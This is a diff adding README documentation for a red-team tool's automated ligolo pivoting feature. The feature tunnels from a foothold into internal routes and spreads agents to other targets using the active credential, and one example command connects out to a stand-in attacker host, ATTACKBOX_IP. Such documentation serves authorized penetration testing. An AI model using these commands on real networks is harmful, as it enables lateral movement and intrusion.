@@ -140,6 +140,22 @@ The deployment utility offers an automated method of deploying C2 beacons, ligol
 **Ligolo**
 Typing `ligolo` will drop you into a ligolo proxy shell. Press CTRL+D to go back to purplesploit cli. 
 
+`ligolo auto` brings up a proxy and a verified tunnel from the selected foothold,
+adds the requested routes, then deploys agents to the other session targets with
+the active credential. Supply the proxy and agent binaries, an address the
+foothold can reach, and one or more route CIDRs:
+
+```text
+ligolo auto --proxy /path/to/proxy --agent /path/to/agent.exe --connect ATTACKBOX_IP:11601 --route 10.10.0.0/24
+ligolo auto stop
+```
+
+Use `--foothold HOST` to override the selected target, `--os linux --ssh-key KEY`
+for an SSH foothold, `--windows-agent` and `--linux-agent` for mixed session
+targets, and `--no-disperse` to set up only the foothold. The proxy host needs
+TUN support and permission to create interfaces and routes. The API binds to
+localhost and its generated credentials live in a private temporary directory.
+
 ---
 # Modules & Operations
 Purplesploit diverges from metasploit by using a two-tier structure with modules and operations.  Modules represent the broader category, while operations are the switch-level differences within similar commands (ex. nxc_ssh module, individual ssh command differences are operations). Purplesploit was architected in this way to declutter while providing the largest amount of options.
